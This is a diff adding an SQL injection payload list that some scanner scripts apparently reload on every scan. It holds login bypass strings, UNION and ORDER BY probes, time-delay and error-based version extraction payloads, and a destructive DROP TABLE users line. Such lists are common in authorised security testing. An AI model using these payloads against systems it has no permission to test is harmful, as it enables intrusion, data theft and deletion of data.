@@ -1,0 +1,23 @@
+# SQL injection payload cheat sheet
+# One payload per line. Lines starting with # are ignored. Blank lines ignored.
+# Edit freely — payload_agent.py, sqli_agent.py reload this file on every scan
+# (no restart needed).
+
+' OR '1'='1
+' OR '1'='1' --
+' OR '1'='1' #
+'; DROP TABLE users; --
+' UNION SELECT NULL--
+' UNION SELECT NULL,NULL--
+' UNION SELECT NULL,NULL,NULL--
+' AND SLEEP(5)--
+'; WAITFOR DELAY '0:0:5'--
+' OR SLEEP(5)#
+1' ORDER BY 1--
+1' ORDER BY 10--
+admin'--
+admin' #
+' OR 1=1 LIMIT 1--
+1 AND 1=CONVERT(int, (SELECT @@version))--
+' AND EXTRACTVALUE(1, CONCAT(0x7e, (SELECT version())))--
+1;SELECT pg_sleep(5)--
